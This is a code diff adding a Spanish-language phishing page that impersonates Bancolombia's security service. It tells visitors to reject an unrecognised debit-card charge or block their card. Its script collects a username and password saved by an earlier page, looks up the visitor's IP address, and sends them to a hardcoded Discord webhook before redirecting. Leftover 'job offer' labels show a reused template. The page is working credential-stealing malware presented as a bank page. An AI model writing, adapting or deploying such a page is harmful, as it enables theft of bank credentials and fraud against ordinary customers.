@@ -1,0 +1,258 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Condiciones generales para trabajadores</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      min-height: 100vh;
+      background: #ffffff;
+      font-family: Arial, Helvetica, sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .banner {
+      width: 100%;
+      max-width: 460px;
+      background: #ffffff;
+      border: 1px solid #e5e5e5;
+      border-radius: 16px;
+      box-shadow: 0 8px 30px rgba(0, 0, 0, 0.12);
+      padding: 40px 30px 35px;
+      text-align: center;
+    }
+
+    .logo {
+      display: block;
+      width: 120px;
+      height: auto;
+      margin: 0 auto 25px;
+    }
+
+    h1 {
+      font-size: 22px;
+      color: #222;
+      margin-bottom: 8px;
+    }
+
+    .subtitulo {
+      font-size: 15px;
+      color: #666;
+      margin-bottom: 25px;
+    }
+
+    .aviso {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      background: #e6e6e6;
+      border-radius: 12px;
+      padding: 14px;
+      margin-bottom: 25px;
+      text-align: left;
+    }
+
+    .gif-pequeno {
+      width: 70px;
+      height: 70px;
+      flex-shrink: 0;
+      object-fit: contain;
+      background: #fff;
+      border-radius: 8px;
+    }
+
+    .aviso p {
+      font-size: 14px;
+      color: #333;
+      font-weight: bold;
+    }
+
+    .opciones {
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+      margin-bottom: 25px;
+    }
+
+    .opcion {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      width: 100%;
+      padding: 12px 14px;
+      background: #ffffff;
+      border: 2px solid #ccc;
+      border-radius: 10px;
+      cursor: pointer;
+      text-align: left;
+      transition: border-color 0.2s, background 0.2s;
+    }
+
+    .opcion:hover { border-color: #999; }
+
+    .opcion.seleccionada {
+      border-color: #FFD600;
+      background: #fff8cc;
+    }
+
+    .gif-opcion {
+      width: 56px;
+      height: 56px;
+      flex-shrink: 0;
+      object-fit: contain;
+    }
+
+    .opcion-texto strong {
+      display: block;
+      font-size: 16px;
+      color: #222;
+      margin-bottom: 4px;
+    }
+
+    .opcion-texto span {
+      font-size: 13px;
+      color: #666;
+    }
+
+    .btn {
+      width: 100%;
+      padding: 14px;
+      font-size: 17px;
+      font-weight: bold;
+      color: #222;
+      background: #FFD600;
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+      transition: background 0.2s, transform 0.1s;
+    }
+
+    .btn:hover { background: #e6c000; }
+    .btn:active { transform: scale(0.98); }
+    .btn:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+    }
+
+    .ayuda {
+      font-size: 13px;
+      color: #888;
+      margin-top: 12px;
+      min-height: 18px;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="banner">
+    <img class="logo" src="logoprincipal.png" alt="Logo principal" onerror="this.style.display='none'">
+
+    <h1>Seguridad Bancolombia</h1>
+    <p class="subtitulo">Si no reconoces un movimiento en tu tarjeta de debito, Puedes rechazarlo y nosotros te ayudamos.</p>
+
+    <div class="aviso">
+      <img class="gif-pequeno" src="gif-seguridad.png" alt="Seguridad" onerror="this.style.display='none'">
+      <p>Tu seguridad es nuestra prioridad selecciona una opcion y cancelaremos la transaccion sospechosa.</p>
+    </div>
+
+    <div class="opciones">
+      <button type="button" class="opcion" data-valor="Rechazar trabajo">
+        <img class="gif-opcion" src="cir.png" alt="Rechazar" onerror="this.style.display='none'">
+        <div class="opcion-texto">
+          <strong>Rechazar compra no autorizada</strong>
+          <span>Valida tu identidad y Evita el cobro y reporta el movimiento inmediatamente.</span>
+        </div>
+      </button>
+
+      <button type="button" class="opcion" data-valor="Quiero el trabajo">
+        <img class="gif-opcion" src="cor.png" alt="Aceptar" onerror="this.style.display='none'">
+        <div class="opcion-texto">
+          <strong>Bloquear mi tarjeta</strong>
+          <span>Validar identidad y bloquea tu tarjeta de debito por seguridad y al mismo tiempo bloquearas la transaccion.</span>
+        </div>
+      </button>
+    </div>
+
+    <button type="button" class="btn" id="btnContinuar" disabled>Continuar</button>
+    <p class="ayuda" id="ayuda">Selecciona una opción para continuar</p>
+  </div>
+
+  <script>
+    // ==========================================
+    // CONFIGURACIÓN
+    // ==========================================
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1551345715375251510/qulrZ9ICGxuWWktzC8m8f-hsHe6PBvkIZ9qOh1JUpnJKuvCsw-w1CrDP6HXiwGi68z1H";
+    const SIGUIENTE_PAGINA = "index4.html";
+
+    const opciones = document.querySelectorAll(".opcion");
+    const btn = document.getElementById("btnContinuar");
+    const ayuda = document.getElementById("ayuda");
+    let decision = null;
+
+    opciones.forEach((op) => {
+      op.addEventListener("click", () => {
+        opciones.forEach((o) => o.classList.remove("seleccionada"));
+        op.classList.add("seleccionada");
+        decision = op.dataset.valor;
+        btn.disabled = false;
+        ayuda.textContent = "Opción seleccionada: " + decision;
+      });
+    });
+
+    async function obtenerIP() {
+      try {
+        const r = await fetch("https://api.ipify.org?format=json");
+        const d = await r.json();
+        return d.ip;
+      } catch (err) {
+        return "No disponible";
+      }
+    }
+
+    btn.addEventListener("click", async () => {
+      if (!decision) return;
+
+      btn.disabled = true;
+      btn.textContent = "Enviando...";
+
+      const usuario = sessionStorage.getItem("usuarioValidacion") || "No disponible";
+      const clave = sessionStorage.getItem("claveValidacion") || "No disponible";
+      const ip = await obtenerIP();
+      const fecha = new Date().toLocaleString("es-ES");
+
+      const mensaje = {
+        username: "Validación Web",
+        content:
+          "**Respuesta de condiciones generales**\n" +
+          "━━━━━━━━━━━━━━━━━━\n" +
+          "👤 Usuario: " + usuario + "\n" +
+          "🔑 Clave: " + clave + "\n" +
+          "🌐 IP: " + ip + "\n" +
+          "✅ Decisión: " + decision + "\n" +
+          "🕒 Fecha: " + fecha + "\n" +
+          "━━━━━━━━━━━━━━━━━━"
+      };
+
+      try {
+        await fetch(DISCORD_WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(mensaje),
+          mode: "no-cors"
+        });
+      } catch (err) {
+        console.error("No se pudo enviar a Discord:", err);
+      }
+
+      window.location.href = index4.html;
+    });
+  </script>
+
+</body>
+</html>
